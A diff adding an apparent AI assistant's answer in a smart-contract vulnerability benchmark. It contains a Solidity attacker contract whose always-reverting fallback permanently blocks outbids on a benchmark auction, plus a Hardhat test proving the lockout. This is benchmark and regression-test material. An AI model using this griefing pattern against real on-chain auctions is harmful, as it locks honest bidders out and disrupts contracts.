@@ -1,0 +1,107 @@
+The problem is that `currentFrontrunner` and `currentBid` are **private** state variables in the original contract (no `public` keyword), so Solidity generates no getter and the ABI exposes no `currentFrontrunner()` function. I can't modify the benchmark contract, so I'll drop that assertion and instead prove the DoS directly: on the unpatched contract the honest higher bid **reverts** (that *is* the denial of service), and I confirm the lockout persists by showing a second honest outbid also fails.
+
+```solidity
+pragma solidity ^0.4.24;
+
+import "../dataset/denial_of_service/auction.sol";
+
+contract AuctionAttack {
+    DosAuction public auction;
+
+    function AuctionAttack(address _auction) public {
+        auction = DosAuction(_auction);
+    }
+
+    // Place a bid, becoming the current frontrunner
+    function attack() public payable {
+        auction.bid.value(msg.value)();
+    }
+
+    // Fallback always reverts so any refund attempt to this contract fails,
+    // which makes the whole bid() transaction of a later bidder revert.
+    function() public payable {
+        revert();
+    }
+}
+```
+
+```javascript
+const fs = require("fs");
+const path = require("path");
+const { expect } = require("chai");
+const { ethers, network } = require("hardhat");
+
+describe("DosAuction denial_of_service", function () {
+  async function deployAuction() {
+    const json = JSON.parse(
+      fs.readFileSync(
+        path.join(
+          __dirname,
+          "../../artifacts/contracts/dataset/denial_of_service/auction.sol/DosAuction.json"
+        )
+      )
+    );
+    const F = await ethers.getContractFactory(json.abi, json.bytecode);
+    const auction = await F.deploy();
+    await auction.waitForDeployment();
+    return auction;
+  }
+
+  it("functional check", async function () {
+    const [bidder1, bidder2] = await ethers.getSigners();
+    const auction = await deployAuction();
+
+    // Honest bidder1 places the first bid.
+    await expect(
+      auction.connect(bidder1).bid({ value: ethers.parseEther("1") })
+    ).to.not.be.reverted;
+
+    const before = await ethers.provider.getBalance(bidder1.address);
+
+    // Honest bidder2 outbids bidder1; bidder1 must be refunded.
+    await expect(
+      auction.connect(bidder2).bid({ value: ethers.parseEther("2") })
+    ).to.not.be.reverted;
+
+    const after = await ethers.provider.getBalance(bidder1.address);
+    expect(after - before).to.equal(ethers.parseEther("1"));
+  });
+
+  it("exploit", async function () {
+    const [honest, honest2] = await ethers.getSigners();
+    const auction = await deployAuction();
+
+    const AttackerF = await ethers.getContractFactory(
+      "contracts/llm/auction_attack.sol:AuctionAttack"
+    );
+    const attacker = await AttackerF.deploy(await auction.getAddress());
+    await attacker.waitForDeployment();
+
+    // Attacker becomes frontrunner with a small bid.
+    await expect(
+      attacker.attack({ value: ethers.parseEther("1") })
+    ).to.not.be.reverted;
+
+    // Honest user tries to outbid with more ether, but the refund to the
+    // malicious frontrunner (whose fallback reverts) makes bid() revert.
+    // This reverting outbid IS the denial of service.
+    await expect(
+      auction.connect(honest).bid({ value: ethers.parseEther("5") })
+    ).to.be.reverted;
+
+    // The lockout is persistent: a second honest bidder with an even larger
+    // bid is also unable to outbid the malicious frontrunner.
+    await expect(
+      auction.connect(honest2).bid({ value: ethers.parseEther("10") })
+    ).to.be.reverted;
+
+    // (currentFrontrunner / currentBid are private in the benchmark contract,
+    //  so success is asserted purely via the persistent revert-based lockout.)
+  });
+});
+```
+
+**Why this now works on the original contract:**
+- The ABI has no `currentFrontrunner()` getter (the field is private), which caused the `is not a function` error. Removing that call fixes the crash.
+- The exploit's true success condition — that no honest bidder can ever outbid the malicious frontrunner — is asserted directly: both higher honest bids revert because `currentFrontrunner.send(...)` to the always-reverting attacker fails.
+- On a correctly **patched** contract (e.g. one that uses a pull-payment/withdraw pattern instead of pushing refunds inside `bid()`), the honest outbids would *not* revert, so this `exploit` test would fail — exactly the regression signal you want.
